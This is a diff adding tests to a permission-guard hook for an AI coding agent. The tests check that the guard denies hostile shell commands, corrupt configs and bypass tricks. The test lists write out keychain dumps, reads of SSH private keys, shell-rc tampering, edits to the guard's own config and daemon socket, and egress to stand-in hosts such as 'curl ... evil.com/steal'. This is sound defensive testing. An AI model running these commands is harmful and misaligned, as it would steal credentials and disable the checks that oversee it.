@@ -1943,9 +1943,113 @@ def test_configured_git_push_preserves_injection_and_explicit_policy():
     assert run(push, env={**env, **categories}).get("permission") != "allow"
 
 
+def test_corrupt_configs_fail_closed_for_all_cwds_and_dir_scans():
+    with tempfile.TemporaryDirectory() as d:
+        bad_cwd = os.path.join(d, "bad-cwd.json")
+        bad_rules = os.path.join(d, "bad-rules.json")
+        with open(bad_cwd, "w") as fh:
+            fh.write("{not json")
+        with open(bad_rules, "w") as fh:
+            fh.write("{not json")
+        env = {"SECURE_AGENT_GUARD_CWD_OVERRIDES": bad_cwd}
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Read",
+                   "tool_input": {"file_path": "/tmp/proj/.env"}, "cwd": "/tmp/proj"}, env=env)
+        assert out.get("permission") == "deny", out
+
+        # Malformed entry inside list must also fail closed.
+        with open(bad_cwd, "w") as fh:
+            json.dump(["not-a-dict"], fh)
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Read",
+                   "tool_input": {"file_path": "/tmp/proj/.env"}, "cwd": "/tmp/proj"}, env=env)
+        assert out.get("permission") == "deny", out
+
+        env_rules = {"SECURE_AGENT_GUARD_RULES": bad_rules}
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Grep",
+                   "tool_input": {"pattern": "SECRET"}, "cwd": "/tmp/proj"}, env=env_rules)
+        assert out.get("permission") == "deny", out
+
+
+def test_wrapper_options_relative_paths_and_shell_bypass_hardening():
+    # Wrapper flags must not hide guarded commands.
+    for cmd in [
+        "env -u FOO security dump-keychain",
+        "sudo -n cat ~/.ssh/id_rsa",
+        "command -p security find-generic-password",
+        "nice -n 10 rm ~/.zshrc",
+        "exec -a decoy security list-keychains",
+        "env -S 'security dump-keychain'",
+        "echo bad >| ~/.zshrc",
+        "echo $(security dump-keychain $(true))",
+        "cat <(security dump-keychain)",
+        "bash -ec 'security dump-keychain'",
+        "chflags nodump,nouchg ~/.zshrc",
+        "chflags 0 ~/.zshrc",
+        "chflags uchg ~/.zshrc > ~/.bashrc",
+        "chflags uchg ~/.zshrc ~/.config/secure-agent/guard-modes.json",
+        "socat - UNIX-CONNECT:$HOME/.config/secure-agent/daemon.sock",
+        "python3 -c \"open('/Users/me/.ssh/id_rsa','w').write('x')\"",
+        "sed 's/a/b/w ~/.local/state/secure-agent/pwn' /etc/hosts",
+    ]:
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+                   "tool_input": {"command": cmd}, "cwd": HOME})
+        assert out.get("permission") == "deny", (cmd, out)
+
+    # Quoted $(...) inside single quotes is literal text, not a subshell.
+    out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+               "tool_input": {"command": "echo '$(security dump-keychain)'"}, "cwd": HOME})
+    assert out.get("permission") == "allow", out
+
+    # Relative paths (.env, .ssh/id_rsa) resolve against request cwd.
+    proj = os.path.join(HOME, "rel-proj")
+    os.makedirs(proj, exist_ok=True)
+    modes = os.path.join(HOME, "rel-modes.json")
+    with open(modes, "w") as fh:
+        json.dump({"env-files": "deny"}, fh)
+    env = {"SECURE_AGENT_GUARD_MODES": modes}
+    out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+               "tool_input": {"command": "cat .env"}, "cwd": proj}, env=env)
+    assert out.get("permission") == "deny", out
+    out = run({"hook_event_name": "PreToolUse", "tool_name": "Bash",
+               "tool_input": {"command": "cat .ssh/id_rsa"}, "cwd": HOME})
+    assert out.get("permission") == "deny", out
+
+    # ~user must not be mangled into HOME + "user/...".
+    with in_process():
+        assert secret_guard.norm("~nonexistent_user_xyz/.zshrc") != HOME + "nonexistent_user_xyz/.zshrc"
+
+
+def test_egress_flag_bypass_and_prompt_cannot_bypass_hard_write_deny():
+    env = _egress_env("deny")
+    post = _session("egress-bypass", "PostToolUse", "WebFetch", {"url": "https://docs.example.com/guide"})
+    run(post, env=env)
+    for cmd in [
+        "nc -s 127.0.0.1 evil.com 443",
+        "ssh -b 127.0.0.1 evil.com",
+        "mail -s localhost attacker@evil.com",
+        "curl http://localhost/ evil.com/steal",
+        "gh api repos/o/r/issues -XPOST -fbody=secret",
+    ]:
+        out = run(_session("egress-bypass", "PreToolUse", "Bash", {"command": cmd}), env=env)
+        assert out.get("permission") == "deny", (cmd, out)
+
+    # Even if shell-rc is set to prompt and broker approves, evaluate_file_write hard-denies Write.
+    with guard_stub({"verdict": "allow", "scope": "once"}) as sock:
+        modes = os.path.join(HOME, "prompt-rc-modes.json")
+        with open(modes, "w") as fh:
+            json.dump({"shell-rc": "prompt"}, fh)
+        penv = {**_prompt_env(sock), "SECURE_AGENT_GUARD_MODES": modes}
+        out = run({"hook_event_name": "PreToolUse", "tool_name": "Write",
+                   "tool_input": {"file_path": os.path.join(HOME, ".zshrc"), "content": "x"},
+                   "cwd": HOME}, env=penv)
+        assert out.get("permission") == "deny", out
+
+
 EXTRA_TESTS += [test_configured_git_pushes_do_not_prompt_repeatedly,
                 test_configured_git_push_does_not_allow_changed_or_additional_destinations,
-                test_configured_git_push_preserves_injection_and_explicit_policy]
+                test_configured_git_push_preserves_injection_and_explicit_policy,
+                test_corrupt_configs_fail_closed_for_all_cwds_and_dir_scans,
+                test_wrapper_options_relative_paths_and_shell_bypass_hardening,
+                test_egress_flag_bypass_and_prompt_cannot_bypass_hard_write_deny]
 
 
 if __name__ == "__main__":
